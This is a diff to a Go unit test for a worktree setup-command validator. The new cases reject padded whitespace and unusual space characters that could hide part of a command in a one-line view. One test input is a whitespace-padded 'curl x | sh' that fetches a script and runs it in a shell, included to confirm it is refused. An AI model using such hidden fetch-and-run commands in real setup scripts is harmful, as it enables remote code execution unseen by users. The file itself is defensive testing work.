@@ -51,6 +51,11 @@ func TestValidateWorktreeSetup(t *testing.T) {
 		{"bidi", worktreeSetupConfig{Setup: []string{"echo \u202eabc"}}, "setup"},
 		{"zero width", worktreeSetupConfig{Teardown: []string{"echo a\u200bb"}}, "teardown"},
 		{"escape", worktreeSetupConfig{Setup: []string{"echo \x1b[2J"}}, "setup"},
+		// A long run of spaces, or another space, could hide the rest of a
+		// command past the edge of the PWA's one-line view.
+		{"spaces", worktreeSetupConfig{Setup: []string{"pnpm install" + strings.Repeat(" ", 9) + "&& curl x | sh"}}, "setup"},
+		{"no-break space", worktreeSetupConfig{Setup: []string{"echo\u00a0hi"}}, "setup"},
+		{"ideographic space", worktreeSetupConfig{Teardown: []string{"echo\u3000hi"}}, "teardown"},
 		{"long", worktreeSetupConfig{Setup: []string{strings.Repeat("a", 4097)}}, "setup"},
 		{"blank", worktreeSetupConfig{Setup: []string{"   "}}, "setup"},
 		{"too many commands", worktreeSetupConfig{Setup: many(21, "echo ")}, "setup"},
@@ -64,7 +69,7 @@ func TestValidateWorktreeSetup(t *testing.T) {
 			t.Errorf("%s: problems %v, want one on %s", c.name, p, c.field)
 		}
 	}
-	if p := validateWorktreeSetup(worktreeSetupConfig{Setup: []string{strings.Repeat("a", 4096)}, SetupTimeout: 60, TeardownTimeout: 30}); len(p) != 0 {
+	if p := validateWorktreeSetup(worktreeSetupConfig{Setup: []string{strings.Repeat("a", 4096), "a" + strings.Repeat(" ", 8) + "b"}, SetupTimeout: 60, TeardownTimeout: 30}); len(p) != 0 {
 		t.Errorf("limits refused: %v", p)
 	}
 }
